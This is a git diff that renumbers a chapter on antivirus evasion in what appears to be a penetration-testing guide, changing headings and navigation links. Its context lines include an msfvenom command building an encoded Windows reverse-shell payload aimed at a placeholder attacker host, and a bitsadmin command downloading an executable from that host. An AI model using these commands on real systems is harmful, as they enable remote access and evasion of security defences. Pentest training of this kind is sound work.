@@ -1,8 +1,8 @@
-# 17 — Antivirus Evasion
+# 16 — Antivirus Evasion
 
 [← Back to index](README.md)
 
-## 17.1 Basic AV Evasion Techniques
+## 16.1 Basic AV Evasion Techniques
 
 ```bash
 # Encoded PowerShell (basic — often bypasses basic AV)
@@ -29,7 +29,7 @@ msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER LPORT=4444 -f raw | \
     msfvenom --platform windows -a x64 -e x64/xor_dynamic -i 10 -f exe -o encoded.exe
 ```
 
-## 17.2 Living off the Land (LOLBins)
+## 16.2 Living off the Land (LOLBins)
 
 ```powershell
 # Download with certutil
@@ -50,4 +50,4 @@ bitsadmin /transfer job http://ATTACKER/file.exe C:\Temp\file.exe
 
 ---
 
-[← Prev: 16 — Metasploit Framework](16-metasploit-framework.md) | [Next: 18 — Reporting →](18-reporting.md)
+[← Prev: 15 — Metasploit Framework](16-metasploit-framework.md) | [Next: 17 — Looting Checklist →](17-looting-checklist.md)
